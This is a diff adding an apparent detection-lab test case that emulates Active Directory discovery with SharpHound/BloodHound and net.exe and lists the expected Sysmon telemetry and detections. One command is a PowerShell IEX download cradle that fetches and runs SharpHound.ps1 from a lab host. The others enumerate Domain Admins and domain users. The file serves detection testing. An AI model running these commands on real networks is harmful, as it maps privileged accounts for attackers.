@@ -1,0 +1,30 @@
+id: ADLAB-015
+name: BloodHound Collection and Net Domain Discovery
+technique: T1087.002
+tactic: discovery
+tool: SharpHound / net.exe
+objective: Collect Active Directory data with SharpHound and enumerate domain groups with net.exe, then confirm both discovery detections.
+destructive: false
+commands:
+  - runner: powershell
+    command: .\SharpHound.exe -c All --zipfilename adlab_collection.zip
+  - runner: powershell
+    command: powershell.exe -NoProfile -Command "IEX (New-Object Net.WebClient).DownloadString('http://10.10.10.50/SharpHound.ps1'); Invoke-BloodHound -CollectionMethod All"
+  - runner: powershell
+    command: net group "Domain Admins" /domain
+  - runner: powershell
+    command: net user /domain
+expected_telemetry:
+  - source: Sysmon
+    event_id: 1
+    notes: Command line containing sharphound, invoke-bloodhound, or collectionmethod
+  - source: Sysmon
+    event_id: 1
+    notes: net.exe / net1.exe command line containing group "domain admins" /domain or user /domain
+detections:
+  - bloodhound_collection
+  - domain_account_discovery_net
+cleanup:
+  - Delete adlab_collection.zip and any SharpHound JSON output from the attacker host
+references:
+  - https://attack.mitre.org/techniques/T1087/002/
